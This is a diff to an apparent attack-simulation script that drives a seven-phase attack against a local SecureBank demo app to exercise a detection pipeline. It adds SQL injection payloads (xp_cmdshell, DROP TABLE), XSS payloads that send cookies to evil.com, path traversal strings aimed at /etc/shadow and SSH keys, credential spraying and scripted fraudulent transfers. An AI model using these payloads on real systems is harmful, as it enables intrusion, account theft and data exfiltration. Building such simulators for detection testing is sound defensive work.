@@ -2,12 +2,12 @@
 """
 CLIF SecureBank — Multi-Stage Attack Simulator
 ===============================================
-Automates a realistic 5-phase cyber attack against the SecureBank
+Automates a realistic 7-phase cyber attack against the SecureBank
 demo app. Each phase maps to MITRE ATT&CK tactics and generates
 logs that the CLIF pipeline detects in real-time.
 
 Usage:
-    python attack.py                          # Full 5-phase attack
+    python attack.py                          # Full 7-phase attack
     python attack.py --phase 2                # Run specific phase only
     python attack.py --target http://host:5000  # Custom target URL
     python attack.py --fast                   # No delays (speed run)
@@ -17,8 +17,10 @@ Phases:
     1. Reconnaissance  — Directory enumeration + port probing
     2. Brute Force     — Credential stuffing (50+ failed logins)
     3. Initial Access   — Login with stolen credentials
-    4. Privilege Esc.   — Admin access + SQL injection attempts
-    5. Exfiltration     — Bulk data download + large transfers
+    4. SQL Injection    — SQLi probes against search API
+    5. XSS Attacks     — Cross-site scripting payloads in profile
+    6. Path Traversal   — Directory traversal on document API
+    7. Exfiltration     — Bulk data download + large transfers
 """
 
 import argparse
@@ -70,6 +72,91 @@ SQLI_PAYLOADS = [
     "' OR ''='",
     "'; INSERT INTO users VALUES('hacker','pwned'); --",
     "1' AND (SELECT COUNT(*) FROM users) > 0 --",
+    "' OR 'x'='x",
+    "1 UNION ALL SELECT NULL,NULL,NULL--",
+    "'; WAITFOR DELAY '0:0:5'--",
+    "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--",
+    "1' ORDER BY 1--",
+    "1' ORDER BY 10--",
+    "1 AND 1=1 UNION ALL SELECT 1,2,3--",
+    "' GROUP BY columnnames HAVING 1=1 --",
+    "1;EXEC xp_cmdshell('dir')--",
+    "admin'/*",
+    "1' AND ASCII(SUBSTRING(username,1,1))>97--",
+    "1 UNION SELECT load_file('/etc/passwd')--",
+    "' OR EXISTS(SELECT * FROM users WHERE username='admin')--",
+    "1'; exec master..xp_cmdshell 'netstat -an'--",
+    "' HAVING 1=1--",
+    "' AND 1=(SELECT COUNT(*) FROM tabname); --",
+    "1 OR 17-7=10",
+    "' UNION SELECT NULL,username||':'||password FROM users--",
+    "1; DROP TABLE users--",
+    "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+    "1' UNION SELECT table_name FROM all_tables--",
+    "'; SHUTDOWN; --",
+]
+
+# XSS payloads
+XSS_PAYLOADS = [
+    '<script>alert("XSS")</script>',
+    '<img src=x onerror=alert(document.cookie)>',
+    '<svg onload=alert("hacked")>',
+    'javascript:alert(1)',
+    '<iframe src="javascript:alert(1)">',
+    '<body onload=alert("XSS")>',
+    '"><script>document.location="http://evil.com/?c="+document.cookie</script>',
+    '<img src=x onerror="eval(atob(\'YWxlcnQoMSk=\'))">',
+    '<div onfocus="alert(1)" contenteditable>',
+    '{{constructor.constructor("alert(1)")()}}',
+    '<script>new Image().src="http://evil.com/?c="+document.cookie</script>',
+    '<input type="text" onfocus="alert(1)" autofocus>',
+    '<marquee onstart=alert(1)>',
+    '<details open ontoggle=alert(1)>',
+    '<video src=x onerror=alert(1)>',
+    '<audio src=x onerror=alert(1)>',
+    '<object data="javascript:alert(1)">',
+    '<embed src="javascript:alert(1)">',
+    '<a href="javascript:alert(1)">Click</a>',
+    '<form action="javascript:alert(1)"><input type=submit>',
+    '"><img src=x onerror=this.src="http://evil.com/?c="+document.cookie>',
+    '<svg/onload=fetch("http://evil.com/?c="+document.cookie)>',
+    "'-alert(1)-'",
+    '"-alert(1)-"',
+    '<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>',
+    '<img src=1 href=1 onerror="javascript:alert(1)">',
+    '<style>@import "http://evil.com/xss.css";</style>',
+    '<script>document.write("<img src=http://evil.com/?c="+document.cookie+">")</script>',
+    '<meta http-equiv="refresh" content="0;url=javascript:alert(1)">',
+    '<table background="javascript:alert(1)">',
+]
+
+# Path traversal payloads
+TRAVERSAL_PAYLOADS = [
+    "../../etc/passwd",
+    "../../../etc/shadow",
+    "..%2f..%2f..%2fetc/passwd",
+    "....//....//etc/passwd",
+    "..\\..\\..\\windows\\system32\\config\\sam",
+    "%2e%2e%2f%2e%2e%2fetc/passwd",
+    "..%252f..%252f..%252fetc/passwd",
+    "../../proc/self/environ",
+    "../../var/log/auth.log",
+    "../../../root/.ssh/id_rsa",
+    "..%c0%af..%c0%afetc/passwd",
+    "..%ef%bc%8f..%ef%bc%8fetc/passwd",
+    "%252e%252e%252fetc/passwd",
+    "..%5c..%5c..%5cwindows/win.ini",
+    "../../etc/hosts",
+    "../../etc/resolv.conf",
+    "../../../var/log/syslog",
+    "../../boot/grub/grub.cfg",
+    "../../etc/crontab",
+    "../../../home/admin/.bash_history",
+    "../../usr/local/etc/apache/httpd.conf",
+    "..\\..\\..\\boot.ini",
+    "../../../etc/mysql/my.cnf",
+    "../../etc/ssh/sshd_config",
+    "../../../etc/nginx/nginx.conf",
 ]
 
 # Directory enumeration paths
@@ -82,6 +169,17 @@ RECON_PATHS = [
     "/wp-login.php", "/administrator", "/console",
     "/api/users", "/api/transactions", "/api/export",
     "/internal", "/staging", "/test", "/dev",
+    "/cgi-bin", "/cgi-bin/test.cgi", "/.svn/entries", "/.DS_Store",
+    "/web.config", "/crossdomain.xml", "/clientaccesspolicy.xml",
+    "/wp-content", "/wp-includes", "/wp-json/wp/v2/users",
+    "/xmlrpc.php", "/api/swagger", "/api/docs", "/graphql",
+    "/metrics", "/prometheus", "/health/detailed", "/info",
+    "/actuator", "/actuator/env", "/actuator/health",
+    "/.well-known/security.txt", "/security.txt",
+    "/api/v3", "/api/internal", "/api/admin",
+    "/uploads", "/temp", "/tmp", "/logs",
+    "/manager/html", "/jmx-console", "/invoker",
+    "/solr", "/jenkins", "/nagios", "/zabbix",
 ]
 
 
@@ -106,7 +204,7 @@ def banner():
     print(f"""
 {C.RED}{C.BOLD}╔══════════════════════════════════════════════════════════════╗
 ║              CLIF SecureBank — Attack Simulator              ║
-║                  Multi-Stage Intrusion Demo                  ║
+║              7-Phase Kill Chain Intrusion Demo               ║
 ╚══════════════════════════════════════════════════════════════╝{C.RESET}
 {C.DIM}Target: {TARGET}    Attacker IP: {ATTACK_IP}{C.RESET}
 """)
@@ -198,7 +296,10 @@ def phase_2_brute_force(target, fast=False):
     # --- Wave 1: Spray fake passwords across many usernames (generates failures) ---
     spray_users = ["admin", "administrator", "root", "sysadmin", "admin",
                    "admin", "john.doe", "jane.smith", "admin", "test",
-                   "user", "guest", "operator", "admin"]
+                   "user", "guest", "operator", "admin",
+                   "admin", "root", "sysadmin", "superuser",
+                   "admin", "john.doe", "mike.ops", "admin",
+                   "dbadmin", "webadmin", "ftpuser", "admin"]
     for username in spray_users:
         batch = random.sample(fake_passwords, min(4, len(fake_passwords)))
         for password in batch:
@@ -259,14 +360,14 @@ def phase_3_initial_access(target, creds, fast=False):
 
 
 # =============================================================================
-# Phase 4: Privilege Escalation + SQL Injection
+# Phase 4: SQL Injection
 # =============================================================================
 
-def phase_4_privesc(target, sess, fast=False):
-    phase_header(4, "Privilege Escalation", "TA0004 Priv Escalation", "T1548 / T1190")
+def phase_4_sqli(target, sess, fast=False):
+    phase_header(4, "SQL Injection", "TA0001 Initial Access", "T1190")
 
-    # 4a: Try to access admin panel
-    status("⬆️", "Attempting to access admin panel...")
+    # 4a: Try to access admin panel (priv esc probe)
+    status("⬆️", "Probing admin panel access...")
     delay(0.5, fast)
 
     r = sess.get(f"{target}/admin", timeout=5)
@@ -274,9 +375,6 @@ def phase_4_privesc(target, sess, fast=False):
         status("✅", f"{C.GREEN}Admin panel accessible!{C.RESET}")
     elif r.status_code == 403:
         status("🚫", f"{C.YELLOW}Access denied (403) — privilege escalation blocked{C.RESET}")
-        status("🚫", "This access attempt was logged as a security event!")
-    else:
-        status("❓", f"Unexpected response: {r.status_code}")
     delay(0.5, fast)
 
     # 4b: SQL injection attacks
@@ -294,41 +392,133 @@ def phase_4_privesc(target, sess, fast=False):
         delay(random.uniform(0.1, 0.3), fast)
 
     print()
-    status("💉", "SQL injection probes complete — all attempts logged by CLIF")
+    status("💉", f"SQL injection probes complete — {len(SQLI_PAYLOADS)} payloads tested and logged")
 
 
 # =============================================================================
-# Phase 5: Data Exfiltration
+# Phase 5: XSS Attacks
 # =============================================================================
 
-def phase_5_exfiltration(target, sess, fast=False):
-    phase_header(5, "Data Exfiltration", "TA0010 Exfiltration", "T1041")
+def phase_5_xss(target, sess, fast=False):
+    phase_header(5, "Cross-Site Scripting (XSS)", "TA0002 Execution", "T1059")
 
-    # 5a: Bulk customer data download
+    status("🕷️", "Launching XSS payloads against profile API...")
+    delay(0.5, fast)
+
+    blocked = 0
+    for payload in XSS_PAYLOADS:
+        try:
+            r = sess.post(f"{target}/api/profile", json={
+                "display_name": payload,
+                "bio": "Normal bio text",
+            }, timeout=5)
+            code = r.status_code
+            if code == 400:
+                blocked += 1
+                marker = f"{C.RED}BLOCKED{C.RESET}"
+            else:
+                marker = f"{C.YELLOW}{code}{C.RESET}"
+            display = payload[:45].replace('\n', '')
+            status("  →", f"XSS: {display:45s} [{marker}]")
+        except requests.exceptions.RequestException:
+            status("  →", f"XSS: {payload[:45]:45s} [TIMEOUT]")
+        delay(random.uniform(0.1, 0.3), fast)
+
+    # Also try XSS in bio field
+    status("🕷️", "Injecting payloads into bio field...")
+    delay(0.3, fast)
+    for payload in XSS_PAYLOADS[:10]:
+        try:
+            r = sess.post(f"{target}/api/profile", json={
+                "display_name": "Normal Name",
+                "bio": payload,
+            }, timeout=5)
+            marker = f"{C.RED}BLOCKED{C.RESET}" if r.status_code == 400 else f"{C.YELLOW}{r.status_code}{C.RESET}"
+            status("  →", f"Bio XSS: {payload[:40]:40s} [{marker}]")
+        except requests.exceptions.RequestException:
+            pass
+        delay(random.uniform(0.05, 0.15), fast)
+
+    print()
+    status("🕷️", f"XSS attack complete — {blocked}/{len(XSS_PAYLOADS)} payloads blocked and logged")
+
+
+# =============================================================================
+# Phase 6: Path Traversal
+# =============================================================================
+
+def phase_6_traversal(target, sess, fast=False):
+    phase_header(6, "Path Traversal", "TA0007 Discovery", "T1083")
+
+    status("📂", "Launching directory traversal attacks against document API...")
+    delay(0.5, fast)
+
+    blocked = 0
+    for payload in TRAVERSAL_PAYLOADS:
+        try:
+            r = sess.get(f"{target}/api/documents/{payload}", timeout=5)
+            code = r.status_code
+            if code == 403:
+                blocked += 1
+                marker = f"{C.RED}BLOCKED{C.RESET}"
+            elif code == 404:
+                marker = f"{C.DIM}404{C.RESET}"
+            else:
+                marker = f"{C.YELLOW}{code}{C.RESET}"
+            status("  →", f"Traversal: {payload[:40]:40s} [{marker}]")
+        except requests.exceptions.RequestException:
+            status("  →", f"Traversal: {payload[:40]:40s} [TIMEOUT]")
+        delay(random.uniform(0.1, 0.3), fast)
+
+    # Also try a legitimate document access for comparison
+    status("📂", "Accessing legitimate document for baseline...")
+    delay(0.3, fast)
+    try:
+        r = sess.get(f"{target}/api/documents/statements/march-2026.pdf", timeout=5)
+        status("  →", f"Legit: statements/march-2026.pdf          [{C.GREEN}{r.status_code}{C.RESET}]")
+    except requests.exceptions.RequestException:
+        pass
+
+    print()
+    status("📂", f"Path traversal complete — {blocked}/{len(TRAVERSAL_PAYLOADS)} attempts blocked and logged")
+
+
+# =============================================================================
+# Phase 7: Data Exfiltration
+# =============================================================================
+
+def phase_7_exfiltration(target, sess, fast=False):
+    phase_header(7, "Data Exfiltration", "TA0010 Exfiltration", "T1041")
+
+    # 5a: Bulk customer data download — multiple pages
     status("📥", "Downloading customer database in bulk...")
     delay(0.5, fast)
 
-    r = sess.get(f"{target}/api/users", params={"page": 1, "per_page": 200}, timeout=10)
-    if r.status_code == 200:
-        data = r.json()
-        count = len(data.get("users", []))
-        status("✅", f"{C.GREEN}Downloaded {count} customer records{C.RESET}")
-    else:
-        status("❌", f"Bulk download returned {r.status_code}")
+    for page in range(1, 6):
+        r = sess.get(f"{target}/api/users", params={"page": page, "per_page": 200}, timeout=10)
+        if r.status_code == 200:
+            data = r.json()
+            count = len(data.get("users", []))
+            status("✅", f"{C.GREEN}Page {page}: Downloaded {count} customer records{C.RESET}")
+        else:
+            status("❌", f"Bulk download page {page} returned {r.status_code}")
+        delay(0.2, fast)
+    delay(0.3, fast)
+
+    # 5b: Full export — multiple formats
+    status("📥", "Triggering full data exports...")
     delay(0.5, fast)
 
-    # 5b: Full export
-    status("📥", "Triggering full data export...")
-    delay(0.5, fast)
-
-    r = sess.get(f"{target}/api/export", params={"format": "json"}, timeout=10)
-    if r.status_code == 200:
-        data = r.json()
-        count = data.get("count", 0)
-        status("✅", f"{C.GREEN}Exported {count} records via /api/export{C.RESET}")
-    else:
-        status("❌", f"Export returned {r.status_code}")
-    delay(0.5, fast)
+    for fmt in ("json", "csv", "xml", "xlsx"):
+        r = sess.get(f"{target}/api/export", params={"format": fmt}, timeout=10)
+        if r.status_code == 200:
+            data = r.json()
+            count = data.get("count", 0)
+            status("✅", f"{C.GREEN}Exported {count} records as {fmt} via /api/export{C.RESET}")
+        else:
+            status("❌", f"Export {fmt} returned {r.status_code}")
+        delay(0.2, fast)
+    delay(0.3, fast)
 
     # 5c: Suspicious large transfer
     status("💸", "Initiating suspicious fund transfer...")
@@ -346,13 +536,27 @@ def phase_5_exfiltration(target, sess, fast=False):
 
     # 5d: Multiple rapid small transfers (structuring pattern)
     status("💸", "Executing rapid micro-transfers (structuring)...")
-    for i in range(5):
+    for i in range(15):
         amt = random.randint(8000, 9999)
+        dest = f"EXT-{random.randint(1000,9999)}"
         sess.post(f"{target}/api/transfer", json={
-            "to": f"EXT-{random.randint(1000,9999)}",
+            "to": dest,
             "amount": amt,
         }, timeout=5)
-        status("  →", f"Transfer #{i+1}: ${amt:,} → EXT-{random.randint(1000,9999)}")
+        status("  →", f"Transfer #{i+1}: ${amt:,} → {dest}")
+        delay(0.05, fast)
+
+    # 5e: Additional large suspicious transfers
+    status("💸", "Executing additional large transfers...")
+    for i in range(5):
+        amt = random.randint(55000, 200000)
+        dest = f"OFFSHORE-{random.randint(10000,99999)}"
+        sess.post(f"{target}/api/transfer", json={
+            "to": dest,
+            "amount": amt,
+            "note": random.choice(["urgent wire", "consulting fee", "investment", "loan repayment", "services"]),
+        }, timeout=5)
+        status("  →", f"Large transfer #{i+1}: ${amt:,} → {dest}")
         delay(0.1, fast)
 
     print()
@@ -366,24 +570,29 @@ def phase_5_exfiltration(target, sess, fast=False):
 def summary(recon_count, brute_attempts, creds):
     print(f"""
 {C.BOLD}{C.RED}{'='*64}
-  ATTACK COMPLETE — FULL KILL CHAIN EXECUTED
+  ATTACK COMPLETE — FULL KILL CHAIN EXECUTED (7 PHASES)
 {'='*64}{C.RESET}
 
   {C.BOLD}Attack Summary:{C.RESET}
     Phase 1 — Recon:          {recon_count} paths enumerated
     Phase 2 — Brute Force:    {brute_attempts} login attempts
     Phase 3 — Initial Access: Authenticated as '{creds[0]}'
-    Phase 4 — Priv Esc:       Admin + {len(SQLI_PAYLOADS)} SQLi probes
-    Phase 5 — Exfiltration:   200+ records + $250K transfer
+    Phase 4 — SQL Injection:  {len(SQLI_PAYLOADS)} SQLi payloads
+    Phase 5 — XSS:            {len(XSS_PAYLOADS) + 10} XSS payloads
+    Phase 6 — Path Traversal: {len(TRAVERSAL_PAYLOADS)} traversal attempts
+    Phase 7 — Exfiltration:   5 bulk pages + 4 exports + $250K + 20 transfers
 
   {C.BOLD}MITRE ATT&CK Coverage:{C.RESET}
     TA0043 Reconnaissance     T1046, T1595
     TA0006 Credential Access  T1110 Brute Force
     TA0001 Initial Access     T1078 Valid Accounts
-    TA0004 Privilege Esc.     T1548, T1190 SQLi
+    TA0001 Initial Access     T1190 SQL Injection
+    TA0002 Execution          T1059 XSS / Script Injection
+    TA0007 Discovery          T1083 Path Traversal
     TA0010 Exfiltration       T1041 Data Transfer
 
   {C.CYAN}{C.BOLD}>>> Now switch to the CLIF SOC Dashboard (localhost:3001)
+  >>> or the Live Feed (localhost:5000/live-feed)
   >>> to see how the pipeline detected every phase! <<<{C.RESET}
 """)
 
@@ -395,7 +604,7 @@ def summary(recon_count, brute_attempts, creds):
 def main():
     parser = argparse.ArgumentParser(description="CLIF SecureBank Attack Simulator")
     parser.add_argument("--target", default="http://localhost:5000", help="Target URL")
-    parser.add_argument("--phase", type=int, choices=[1,2,3,4,5], help="Run specific phase only")
+    parser.add_argument("--phase", type=int, choices=[1,2,3,4,5,6,7], help="Run specific phase only")
     parser.add_argument("--fast", action="store_true", help="No delays between actions")
     parser.add_argument("--interactive", action="store_true", help="Pause between phases")
     args = parser.parse_args()
@@ -421,7 +630,13 @@ def main():
     creds = ("admin", "Admin@2026!")
     sess = None
 
-    phases = [args.phase] if args.phase else [1, 2, 3, 4, 5]
+    phases = [args.phase] if args.phase else [1, 2, 3, 4, 5, 6, 7]
+
+    def ensure_session():
+        nonlocal sess
+        if not sess:
+            sess = phase_3_initial_access(TARGET, creds, args.fast)
+        return sess
 
     if 1 in phases:
         found = phase_1_recon(TARGET, args.fast)
@@ -440,16 +655,26 @@ def main():
             input(f"\n  {C.CYAN}Press Enter for Phase 4...{C.RESET}")
 
     if 4 in phases:
-        if not sess:
-            sess = phase_3_initial_access(TARGET, creds, args.fast)
-        phase_4_privesc(TARGET, sess, args.fast)
+        ensure_session()
+        phase_4_sqli(TARGET, sess, args.fast)
         if args.interactive:
             input(f"\n  {C.CYAN}Press Enter for Phase 5...{C.RESET}")
 
     if 5 in phases:
-        if not sess:
-            sess = phase_3_initial_access(TARGET, creds, args.fast)
-        phase_5_exfiltration(TARGET, sess, args.fast)
+        ensure_session()
+        phase_5_xss(TARGET, sess, args.fast)
+        if args.interactive:
+            input(f"\n  {C.CYAN}Press Enter for Phase 6...{C.RESET}")
+
+    if 6 in phases:
+        ensure_session()
+        phase_6_traversal(TARGET, sess, args.fast)
+        if args.interactive:
+            input(f"\n  {C.CYAN}Press Enter for Phase 7...{C.RESET}")
+
+    if 7 in phases:
+        ensure_session()
+        phase_7_exfiltration(TARGET, sess, args.fast)
 
     summary(recon_count, brute_attempts, creds)
 
